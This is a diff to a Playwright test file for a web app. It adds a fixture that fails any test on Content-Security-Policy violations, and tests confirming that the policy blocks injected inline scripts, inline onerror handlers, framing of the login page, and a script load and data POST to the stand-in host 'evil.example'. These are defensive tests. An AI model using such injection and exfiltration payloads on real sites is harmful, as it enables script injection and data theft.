@@ -37,13 +37,20 @@ def page(browser, base_url, app_ctx):  # app_ctx empties the database, so an acc
     context = browser.new_context()
     page = context.new_page()
     page.errors = []
+    page.csp_violations = []
     page.on('pageerror', lambda error: page.errors.append(str(error)))
+    # The app sends a strict Content-Security-Policy, so every test doubles as a check that nothing the
+    # page does is blocked by it: a violation anywhere fails the test at the end.
+    context.expose_function('reportCspViolation', lambda description: page.csp_violations.append(description))
+    context.add_init_script("""document.addEventListener('securitypolicyviolation', e =>
+        window.reportCspViolation(e.violatedDirective + ' blocked ' + e.blockedURI));""")
     page.goto(base_url)
     # Colors fade over 150ms; axe sampling mid-fade reads blended colors and reports false contrast failures.
     page.add_style_tag(content='*, *::before, *::after { transition: none !important; animation: none !important; }')
     yield page
     context.close()
     assert page.errors == [], 'the page raised JavaScript errors'
+    assert page.csp_violations == [], 'the Content-Security-Policy blocked something the page needs'
 
 
 def stub_json(page, pattern, body, status=200):
@@ -734,4 +741,59 @@ def test_a_fresh_analysis_also_shows_the_expiry(page):
     stub_json(page, '**/jobs/1', {'jobId': 1, 'status': 'done', 'expiresAt': '2026-11-06T10:00:00', 'result': FULL_RESULT})
     submit_analysis(page)
     assert 'This link works until' in page.inner_text('.report-toolbar')
+
+
+# ---- the Content-Security-Policy really blocks what it should
+
+def test_an_injected_inline_script_does_not_run(page):
+    page.evaluate("""() => {
+        const script = document.createElement('script');
+        script.textContent = 'window.__pwned = true';
+        document.body.appendChild(script);
+    }""")
+    page.wait_for_function('true')
+    assert page.evaluate('window.__pwned') is None
+    assert any('script-src' in v for v in page.csp_violations)
+    page.csp_violations.clear()  # expected here; the fixture would otherwise fail the test
+
+
+def test_an_injected_inline_event_handler_does_not_run(page):
+    page.evaluate("""() => {
+        const img = document.createElement('img');
+        img.setAttribute('onerror', 'window.__pwned = true');
+        img.src = 'x';
+        document.body.appendChild(img);
+    }""")
+    page.wait_for_timeout(300)
+    assert page.evaluate('window.__pwned') is None
+    page.csp_violations.clear()
+
+
+def test_a_script_from_another_site_is_not_loaded(page):
+    page.evaluate("""() => {
+        const script = document.createElement('script');
+        script.src = 'https://evil.example/steal.js';
+        document.body.appendChild(script);
+    }""")
+    page.wait_for_timeout(300)
+    assert any('script-src' in v and 'evil.example' in v for v in page.csp_violations)
+    page.csp_violations.clear()
+
+
+def test_the_page_cannot_send_data_to_another_site(page):
+    result = page.evaluate("""() => fetch('https://evil.example/collect', {method: 'POST', body: 'x'})
+        .then(() => 'sent', () => 'blocked')""")
+    assert result == 'blocked'
+    page.wait_for_timeout(300)  # the browser reports the violation just after the request fails
+    assert any('connect-src' in v for v in page.csp_violations)
+    page.csp_violations.clear()
+
+
+def test_the_app_cannot_be_framed_by_another_page(page, base_url):
+    page.goto('about:blank')
+    page.set_content(f'<iframe id="victim" src="{base_url}/login" width="400" height="300"></iframe>')
+    page.wait_for_timeout(800)
+    framed = [f for f in page.frames if f != page.main_frame]
+    assert framed, 'the iframe did not even attempt to load'
+    assert not framed[0].query_selector('#password'), 'the login form rendered inside a foreign frame'
 
